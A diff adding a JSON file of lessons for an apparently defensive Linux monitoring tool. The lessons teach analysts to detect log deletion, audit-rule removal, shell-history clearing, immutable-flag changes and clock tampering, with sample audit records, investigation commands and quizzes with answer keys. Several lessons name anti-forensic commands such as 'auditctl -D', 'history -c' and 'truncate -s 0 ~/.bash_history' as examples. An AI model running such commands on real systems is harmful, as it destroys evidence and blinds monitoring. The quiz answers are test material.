+     "epoch seconds.milliseconds and the event serial number; ausearch -i shows it as a date"
+    ],
+    [
+     "pid=1 comm=systemd",
+     "systemd did it, on someone's request"
+    ],
+    [
+     "unit=rsyslog",
+     "which service"
+    ],
+    [
+     "auid=4294967295",
+     "'unset': the request did not come from a login session (4294967295 is -1)"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Who asked systemd to stop it",
+     "cmd": "sudo journalctl -u rsyslog --since '10 min ago' --no-pager | tail -5; sudo grep -E 'COMMAND=.*(systemctl|service).*(stop|disable|mask)' /var/log/auth.log | tail -5",
+     "expect": "systemd[1]: Stopping rsyslog.service ...\nsudo: mint : TTY=pts/0 ; PWD=/home/mint ; USER=root ; COMMAND=/usr/bin/systemctl stop rsyslog",
+     "interpret": "systemd always performs the stop; the sudo line shows the person who asked."
+    },
+    {
+     "title": "Is it running again",
+     "cmd": "systemctl is-active auditd rsyslog systemd-journald cybershield-dfir",
+     "expect": "active\nactive\nactive\nactive",
+     "interpret": "Anything inactive means a blind spot that is still open."
+    },
+    {
+     "title": "What happened while it was down",
+     "cmd": "cybershield --top 10 --hours 2",
+     "expect": "...",
+     "interpret": "Events from the sources that stayed up (vault, FIM, other logs) cover the gap; the vault keeps what was detected before."
+    }
+   ],
+   "benign": [
+    "Package upgrade of the service (dpkg restarts it)",
+    "Shutdown or reboot (excluded)",
+    "An administrator's documented restart"
+   ],
+   "malicious": [
+    "Stopped from a session and never restarted",
+    "Stopped right before other suspicious detections",
+    "Masked (systemctl mask) so it cannot start"
+   ],
+   "quiz": [
+    {
+     "q": "auid=4294967295 in an audit record means:",
+     "options": [
+      "root did it",
+      "the action did not come from a login session",
+      "the record is corrupt",
+      "user 4294967295 exists"
+     ],
+     "answer": 1,
+     "why": "4294967295 is (unsigned) -1: no login uid was set, typical of services and boot jobs."
+    },
+    {
+     "q": "Why does stopping a logging service matter even if nothing else happens?",
+     "options": [
+      "It uses CPU",
+      "Everything after the stop is unrecorded by that source: a blind spot",
+      "It deletes old logs",
+      "It changes the clock"
+     ],
+     "answer": 1,
+     "why": "Defence impairment is about creating blind spots for what comes next."
+    }
+   ]
+  },
+  "cs-lin-019": {
+   "objectives": [
+    "Read an auditd SYSCALL record for a deletion",
+    "Separate routine rotation from destruction using the program, the session and the files"
+   ],
+   "concept": "Deleting, renaming or emptying files in /var/log destroys evidence (ATT&CK T1685.006). auditd watches /var/log with key cs_logwipe. Logs are also rotated every day by logrotate, journald, package tools and some boot jobs, so the rule excludes those programs and, for jobs that use generic tools (rm, gzip, mv) such as dmesg's or process accounting's daily savelog, it judges the files touched: only when every file of the event is that job's own rotated log.",
+   "sample": "type=SYSCALL msg=audit(1796813514.221:1204): arch=c000003e syscall=263 success=yes exit=0 a0=ffffff9c a1=55d2c8 a2=0 a3=0 items=2 ppid=3120 pid=3388 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=3 comm=\"rm\" exe=\"/usr/bin/rm\" subj=unconfined key=\"cs_logwipe\"",
+   "fields": [
+    [
+     "syscall=263",
+     "unlinkat: delete (on x86-64; arch=c000003e). 82 rename, 76/77 truncate"
+    ],
+    [
+     "auid=1000 ses=3 tty=pts0",
+     "a person (uid 1000) in login session 3 on a terminal"
+    ],
+    [
+     "uid=0",
+     "acting as root (via sudo)"
+    ],
+    [
+     "comm/exe",
+     "rm, /usr/bin/rm"
+    ],
+    [
+     "items=2",
+     "two PATH records follow: the folder and the deleted file"
+    ],
+    [
+     "key=cs_logwipe",
+     "the CyberShield rule that recorded it"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Which files",
+     "cmd": "sudo ausearch -k cs_logwipe -i --start recent | grep -E 'type=PATH|proctitle' | tail -6",
+     "expect": "type=PROCTITLE ... proctitle=rm /var/log/syslog.1\ntype=PATH ... name=/var/log/syslog.1 nametype=DELETE",
+     "interpret": "nametype=DELETE marks the removed file; PROCTITLE shows the full command line."
+    },
+    {
+     "title": "Who, from where",
+     "cmd": "sudo ausearch -k cs_logwipe -i --start recent | grep SYSCALL | tail -2",
+     "expect": "... auid=mint uid=root tty=pts0 ses=3 comm=rm exe=/usr/bin/rm ...",
+     "interpret": "A person in a session deleting logs by hand is the main case this rule exists for."
+    },
+    {
+     "title": "Compare with the vault",
+     "cmd": "sudo cybershield --verify && cybershield --top 20 --hours 6",
+     "expect": "[VERIFIED] All ... audit entries intact (HMAC-SHA256)",
+     "interpret": "The detections made before the wipe are still there, chained and (with a mirror) off the machine."
+    }
+   ],
+   "benign": [
+    "logrotate, journald, dpkg/apt (excluded by binary)",
+    "Boot jobs recreating their own log outside any session (gpu-manager, Xorg)",
+    "Daily rotation of dmesg and process accounting archives (excluded by file)",
+    "An administrator freeing space, documented"
+   ],
+   "malicious": [
+    "rm, truncate, shred or > on auth.log, syslog, audit logs or wtmp/btmp from a session",
+    "Deletion right after other detections",
+    "History of the same session also cleared (cs-lin-020)"
+   ],
+   "quiz": [
+    {
+     "q": "Why does the rule judge rm by the files it touched, not by the program name?",
+     "options": [
+      "rm is always malicious",
+      "An attacker uses the same rm, gzip and mv as the rotation jobs",
+      "rm cannot be audited",
+      "To save CPU"
+     ],
+     "answer": 1,
+     "why": "Excluding the program would also exclude the attacker; only the exact files of a known rotation are safe to exclude."
+    },
+    {
+     "q": "What does syscall=263 mean on x86-64?",
+     "options": [
+      "open",
+      "unlinkat (delete)",
+      "execve",
+      "rename"
+     ],
+     "answer": 1,
+     "why": "263 is unlinkat; ausearch -i translates it for you."
+    },
+    {
+     "q": "Logs were deleted. Where do the earlier detections survive?",
+     "options": [
+      "Nowhere",
+      "In /tmp",
+      "In the HMAC-chained vault and its remote mirror",
+      "In the shell history"
+     ],
+     "answer": 2,
+     "why": "The vault is separate, chained and can be mirrored, precisely for this case."
+    }
+   ]
+  },
+  "cs-lin-021": {
+   "objectives": [
+    "Read a CONFIG_CHANGE record",
+    "Restore the audit rules and see what was missed"
+   ],
+   "concept": "auditctl -D (delete all rules), auditctl -d (one rule) or auditctl -e 0 (disable auditing) leave the kernel blind to everything CyberShield watches. The kernel records the change itself as CONFIG_CHANGE, with the login uid of who did it. Changes with no login session (auid unset) are the boot loading the rules, and are excluded.",
+   "sample": "type=CONFIG_CHANGE msg=audit(1796813890.004:1311): auid=1000 ses=3 subj=unconfined op=remove_rule key=\"cs_logwipe\" list=4 res=1",
+   "fields": [
+    [
+     "op=remove_rule",
+     "a rule was removed (audit_enabled=0 would mean auditing was switched off)"
+    ],
+    [
+     "key=cs_logwipe",
+     "which CyberShield rule disappeared"
+    ],
+    [
+     "auid=1000 ses=3",
+     "who, in which session"
+    ],
+    [
+     "res=1",
+     "it succeeded"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "How many rules are loaded now",
+     "cmd": "sudo auditctl -l | wc -l; sudo auditctl -s | grep enabled",
+     "expect": "0\nenabled 1",
+     "interpret": "0 rules: blind. enabled 0: auditing off. enabled 2: locked (rules cannot change until reboot)."
+    },
+    {
+     "title": "Load them again",
+     "cmd": "sudo augenrules --load && sudo auditctl -l | wc -l",
+     "expect": "15",
+     "interpret": "augenrules rebuilds from /etc/audit/rules.d/, including CyberShield's."
+    },
+    {
+     "title": "Who removed them",
+     "cmd": "sudo ausearch -m CONFIG_CHANGE -i --start today | tail -4",
+     "expect": "type=CONFIG_CHANGE ... auid=mint ses=3 op=remove_rule key=cs_logwipe ...",
+     "interpret": "Then look at what that session did just before (sudo lines, other detections)."
+    }
+   ],
+   "benign": [
+    "Boot loading the rules (auid unset: excluded)",
+    "An administrator reloading rules with augenrules (remove then add in the same second)"
+   ],
+   "malicious": [
+    "Rules removed and not re-added",
+    "auditing disabled (audit_enabled=0)",
+    "Followed by actions those rules would have recorded"
+   ],
+   "quiz": [
+    {
+     "q": "Which auditctl setting prevents rules from being changed until the next reboot?",
+     "options": [
+      "-e 0",
+      "-e 1",
+      "-e 2",
+      "-D"
+     ],
+     "answer": 2,
+     "why": "-e 2 locks the configuration; an attacker then has to reboot, which is itself visible."
+    },
+    {
+     "q": "Why are CONFIG_CHANGE records with auid=4294967295 excluded?",
+     "options": [
+      "They are fake",
+      "They come from the boot loading the rules, not from a session",
+      "They cannot be parsed",
+      "They are always benign attacks"
+     ],
+     "answer": 1,
+     "why": "At boot the rules are loaded by a service, with no login uid."
+    }
+   ]
+  },
+  "cs-lin-020": {
+   "objectives": [
+    "Know where shell history lives and why it is weak evidence",
+    "Tell normal trimming from deliberate clearing"
+   ],
+   "concept": "Bash writes ~/.bash_history when a shell exits, and trims it to HISTFILESIZE lines. Intruders clear it (history -c; > ~/.bash_history; ln -sf /dev/null) to hide their commands (T1070.003). History is weak evidence (it is written late, can be edited, and is per shell), but its sudden disappearance is a strong signal. CyberShield fingerprints each line, so normal trimming of the oldest lines is not reported; truncation or deletion is.",
+   "sample": "2026-12-08T21:42:10.330Z oem cybershield-fim: TRUNCATED category=history path=/home/mint/.bash_history size=48213->0 sha256=9f2c41d0a7b3->e3b0c44298fc owner=mint context=interactive",
+   "fields": [
+    [
+     "TRUNCATED",
+     "the file shrank in a way that is not trimming of old lines"
+    ],
+    [
+     "size=48213->0",
+     "emptied"
+    ],
+    [
+     "sha256=...->e3b0c44298fc",
+     "e3b0c442... is the SHA-256 of empty content"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "What is left",
+     "cmd": "wc -l ~/.bash_history; ls -l ~/.bash_history",
+     "expect": "0 /home/mint/.bash_history",
+     "interpret": "Also check whether it became a link to /dev/null (ls -l shows ->)."
+    },
+    {
+     "title": "Recover the commands from auditd",
+     "cmd": "sudo ausearch -k cs_exec -i --start today | grep -E 'proctitle' | tail -20",
+     "expect": "type=PROCTITLE ... proctitle=truncate -s 0 /home/mint/.bash_history",
+     "interpret": "auditd records every program started in a login session (cs_exec), independent of the shell's history. Shell builtins (history -c, > file, echo) start no program, so they leave no execve record: then the FIM record and the surrounding commands are what you have."
+    },
+    {
+     "title": "Check the shell settings",
+     "cmd": "grep -E 'HISTFILE|HISTSIZE|HISTFILESIZE|unset HIST' ~/.bashrc ~/.profile /etc/bash.bashrc",
+     "expect": "HISTSIZE=1000\nHISTFILESIZE=2000",
+     "interpret": "unset HISTFILE or HISTFILESIZE=0 added to a profile is a lasting way to stop history."
+    }
+   ],
+   "benign": [
+    "You cleared it yourself, deliberately",
+    "A privacy tool (BleachBit) run by you"
+   ],
+   "malicious": [
+    "Cleared in the same session as other detections",
+    "Linked to /dev/null",
+    "History of root or a service account emptied"
+   ],
+   "quiz": [
+    {
+     "q": "Why is shell history weak evidence?",
+     "options": [
+      "It is encrypted",
+      "It is written late, per shell, and easy to edit",
+      "It is only kept for root",
+      "It is stored in the kernel"
+     ],
+     "answer": 1,
+     "why": "Treat it as a hint; auditd records what was executed independently."
+    },
+    {
+     "q": "Bash trims the oldest lines at HISTFILESIZE. How does CyberShield avoid alerting on that?",
+     "options": [
+      "It ignores history",
+      "It fingerprints lines and reports only shrinking that is not removal of the oldest ones",
+      "It waits a day",
+      "It needs root"
+     ],
+     "answer": 1,
+     "why": "Per-line fingerprints distinguish 'oldest lines dropped' from 'emptied or edited'."
+    }
+   ]
+  },
+  "cs-lin-031": {
+   "objectives": [
+    "Know what the immutable (i) and append-only (a) attributes do",
+    "Read lsattr output"
+   ],
+   "concept": "chattr +i makes a file unchangeable even by root until the flag is removed; +a allows only appending, which is how some systems protect logs. Removing these flags from protected files is preparation for changing or deleting them (defence impairment). Your own /root is immutable: removing that flag would be reported too.",
+   "sample": "2026-12-08T21:50:02.712Z oem cybershield-fim: ATTR_REMOVED category=attr path=/var/log/cs-lab.log flags=a now=--------------e------- owner=root context=interactive",
+   "fields": [
+    [
+     "ATTR_REMOVED",
+     "an attribute was taken away"
+    ],
+    [
+     "flags=a",
+     "which one: a = append-only, i = immutable"
+    ],
+    [
+     "now=",
+     "the full lsattr flags after the change (e = extents, a normal ext4 flag)"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Read the attributes",
+     "cmd": "lsattr -d /root /var/log; sudo lsattr /var/log/*.log 2>/dev/null | grep -E '^....i|^.....a' ",
+     "expect": "----i---------e------- /root",
+     "interpret": "Position 5 is i, position 6 is a. e is normal on ext4."
+    },
+    {
+     "title": "Who removed it",
+     "cmd": "sudo ausearch -i --start recent -x /usr/bin/chattr | grep -E 'proctitle|SYSCALL' | tail -4",
+     "expect": "proctitle=chattr -a /var/log/cs-lab.log ... auid=mint ses=3",
+     "interpret": "Only root can change i and a; look at the session behind it."
+    }
+   ],
+   "benign": [
+    "An administrator unlocking a file to update it, then locking it again"
+   ],
+   "malicious": [
+    "Flags removed from logs or system binaries and not set back",
+    "Followed by deletion of the same files (cs-lin-019)"
+   ],
+   "quiz": [
+    {
+     "q": "Can root delete a file with the immutable flag?",
+     "options": [
+      "Yes, root can do anything",
+      "No, not until the flag is removed",
+      "Only after a reboot",
+      "Only with rm -f"
+     ],
+     "answer": 1,
+     "why": "The flag blocks root too; that is why removing it is the telling step."
+    }
+   ]
+  },
+  "cs-lin-032": {
+   "objectives": [
+    "Recognise immutable files used to protect malware",
+    "Remove the flag safely to clean up"
+   ],
+   "concept": "Attackers also use chattr +i the other way round: to stop administrators and cleanup tools from deleting their files (cryptominers in /tmp are a common case). CyberShield reports attributes set in places where malware typically hides: /tmp, /var/tmp, /dev/shm and similar.",
+   "sample": "2026-12-08T21:55:40.120Z oem cybershield-fim: ATTR_ADDED category=attr path=/tmp/cs-lab flags=i now=----i---------e------- owner=root context=interactive",
+   "fields": [
+    [
+     "ATTR_ADDED",
+     "an attribute was set"
+    ],
+    [
+     "flags=i",
+     "immutable"
+    ],
+    [
+     "path=/tmp/...",
+     "a temporary folder: nothing there should need protecting"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Find immutable files in temporary folders",
+     "cmd": "sudo lsattr -R /tmp /var/tmp /dev/shm 2>/dev/null | grep -E '^....i'",
+     "expect": "----i---------e------- /tmp/cs-lab",
+     "interpret": "Any hit deserves a look at the file and its process."
+    },
+    {
+     "title": "Inspect, then remove the flag to clean up",
+     "cmd": "sudo file /tmp/cs-lab; sudo sha256sum /tmp/cs-lab; sudo chattr -i /tmp/cs-lab",
+     "expect": "/tmp/cs-lab: empty",
+     "interpret": "Hash and keep a copy before deleting: the file is evidence."
+    }
+   ],
+   "benign": [
+    "Very rare in temporary folders"
+   ],
+   "malicious": [
+    "Executables or scripts made immutable in /tmp, /var/tmp or /dev/shm",
+    "A process that re-creates its file when deleted"
+   ],
+   "quiz": [
+    {
+     "q": "Why would malware make its own file immutable?",
+     "options": [
+      "To run faster",
+      "So that rm and cleanup tools fail, even as root",
+      "To hide it from ls",
+      "To encrypt it"
+     ],
+     "answer": 1,
+     "why": "Until someone runs chattr -i, deletion fails with 'Operation not permitted'."
+    }
+   ]
+  },
+  "cs-lin-022": {
+   "objectives": [
+    "Explain why unsynchronised time damages evidence",
+    "Check and restore NTP"
+   ],
+   "concept": "Every record is only as good as its time. If the system clock is not synchronised, events from this machine no longer line up with other machines, network logs or the TSA timestamps of the reports. CyberShield's health check reports CLOCK_UNSYNCHRONISED when NTP is off or not synchronised.",
+   "sample": "2026-12-08T22:00:00.003Z oem cybershield-health: CLOCK_UNSYNCHRONISED ntp=no",
+   "fields": [
+    [
+     "cybershield-health:",
+     "CyberShield's own health monitor"
+    ],
+    [
+     "ntp=no",
+     "timedatectl reports the clock as not synchronised"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Check the clock",
+     "cmd": "timedatectl",
+     "expect": "System clock synchronized: yes\n              NTP service: active\n          RTC in local TZ: no",
+     "interpret": "synchronized: yes and RTC in local TZ: no are what you want."
+    },
+    {
+     "title": "Turn NTP on",
+     "cmd": "sudo timedatectl set-ntp true && sleep 5 && timedatectl show -p NTPSynchronized --value",
+     "expect": "yes",
+     "interpret": "systemd-timesyncd synchronises in a few seconds when the network is up."
+    }
+   ],
+   "benign": [
+    "No network yet at boot",
+    "A virtual machine paused and resumed"
+   ],
+   "malicious": [
+    "NTP switched off by someone before other activity (to confuse timelines)"
+   ],
+   "quiz": [
+    {
+     "q": "Why does an unsynchronised clock matter for an investigation?",
+     "options": [
+      "It slows the system",
+      "Events no longer line up across sources, so the timeline cannot be trusted",
+      "It deletes logs",
+      "It disables sudo"
+     ],
+     "answer": 1,
+     "why": "Correlation across sources depends on a shared, correct time."
+    }
+   ]
+  },
+  "cs-lin-023": {
+   "objectives": [
+    "Recognise a clock jump and its causes",
+    "Know what a local-time RTC does twice a year"
+   ],
+   "concept": "A jump of more than two minutes between two health checks means the clock was set: by an administrator, by NTP correcting a large error at boot, or by someone trying to make events look older or newer. With the hardware clock (RTC) kept in local time, every daylight-saving change and every dual-boot produces jumps; keeping the RTC in UTC removes them (--doctor checks it).",
+   "sample": "2026-12-08T08:02:11.507Z oem cybershield-health: CLOCK_JUMP delta=3604s",
+   "fields": [
+    [
+     "CLOCK_JUMP",
+     "the wall clock moved more than two minutes relative to the monotonic clock"
+    ],
+    [
+     "delta=3604s",
+     "how far, and in which direction (positive: forward)"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "When and by whom",
+     "cmd": "journalctl -b --no-pager | grep -iE 'time has been changed|clock|timesyncd' | tail -5",
+     "expect": "systemd-timesyncd[612]: Initial clock synchronization to ...",
+     "interpret": "timesyncd correcting at boot is routine; a 'date -s' or timedatectl set-time in auth.log is a person."
+    },
+    {
+     "title": "Is the RTC in UTC",
+     "cmd": "timedatectl | grep 'RTC in local TZ'; sudo cybershield --doctor | grep -i 'hardware clock'",
+     "expect": "RTC in local TZ: no\n[OK  ] Hardware clock (RTC) kept in UTC, 0 s from the system clock",
+     "interpret": "A local-time RTC jumps an hour at DST changes."
+    }
+   ],
+   "benign": [
+    "NTP correcting at boot after a long power-off",
+    "A local-time RTC at DST changes (fix it)"
+   ],
+   "malicious": [
+    "Clock set by hand from a session shortly before or after other detections"
+   ],
+   "quiz": [
+    {
+     "q": "With the RTC in local time, when do jumps of about one hour appear?",
+     "options": [
+      "Every boot",
+      "At daylight-saving changes and on dual-boot",
+      "Never",
+      "Only on servers"
+     ],
+     "answer": 1,
+     "why": "The RTC carries local time, so the OS shifts by the DST offset; keep it in UTC on Linux."
+    }
+   ]
+  }
+ }
+}
